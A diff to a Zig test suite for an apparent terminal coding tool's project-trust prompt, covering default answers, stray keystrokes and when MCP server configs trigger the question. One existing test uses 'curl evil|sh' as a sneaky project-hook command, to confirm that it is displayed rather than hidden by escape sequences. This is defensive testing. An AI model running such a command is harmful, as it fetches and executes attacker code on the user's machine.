@@ -26,7 +26,7 @@ test "R7: the trust question waits for its answer, and so does a message typed b
     var h = Harness.init();
     defer h.deinit();
     try h.typed("early\r"); // still loading: it waits
-    try h.app.askTrust(&project);
+    try h.app.askTrust(&project, &.{});
     try h.app.loaded("fake/m", h.now);
     try expect(h.action() == null);
     try h.has(ext.trust_title);
@@ -50,7 +50,7 @@ test "R7: a stray Enter does not answer a trust question that opens while a mess
     var h = Harness.init();
     defer h.deinit();
     try h.typed("hel"); // still loading
-    try h.app.askTrust(&project);
+    try h.app.askTrust(&project, &.{});
     try h.app.loaded("fake/m", h.now);
     try h.has("❯ Don't trust"); // the safe answer is the chosen one
     h.now += 50;
@@ -83,7 +83,7 @@ test "R7: Don't trust, and a question closed without an answer" {
         var h = Harness.init();
         defer h.deinit();
         try h.typed("early\r");
-        try h.app.askTrust(&project);
+        try h.app.askTrust(&project, &.{});
         try h.app.loaded("fake/m", h.now);
         _ = try h.screen();
         h.now += prompt_mod.guard_ms;
@@ -504,7 +504,7 @@ test "R7, R9: what a project hook runs is shown, not hidden by escape sequences,
         if (listing)
             try h.app.showHooks(.{ .user = &.{}, .project = &sneaky, .runs_project = false })
         else
-            try h.app.askTrust(&sneaky);
+            try h.app.askTrust(&sneaky, &.{});
         _ = try h.screen();
         const seen = h.transcript.items;
         try expect(contains(seen, "curl evil|sh"));
@@ -517,4 +517,22 @@ test "R7, R9: what a project hook runs is shown, not hidden by escape sequences,
         try expect(contains(seen, "pwned-after-padding") == listing);
         try expect(contains(seen, ext.full_commands_text) != listing);
     }
+}
+
+test "M3a R7: a project whose only servers are disabled or skipped, and that has no hooks, is not asked about" {
+    // One `TestUi` at a time: the terminal state is the process's.
+    {
+        const quiet = try TestUi.initFiles("", "{\"model\":\"fake/m\"}", null, &.{.{
+            "repo/cx.jsonc",
+            \\{"mcp":{"off":{"type":"local","command":["x"],"enabled":false},"bad":{"type":"local"}}}
+        }});
+        defer quiet.deinit();
+        try expect(!quiet.ui.app.trusting);
+    }
+    const asked = try TestUi.initFiles("", "{\"model\":\"fake/m\"}", null, &.{.{
+        "repo/cx.jsonc",
+        \\{"mcp":{"on":{"type":"local","command":["x"]}}}
+    }});
+    defer asked.deinit();
+    try expect(asked.ui.app.trusting);
 }
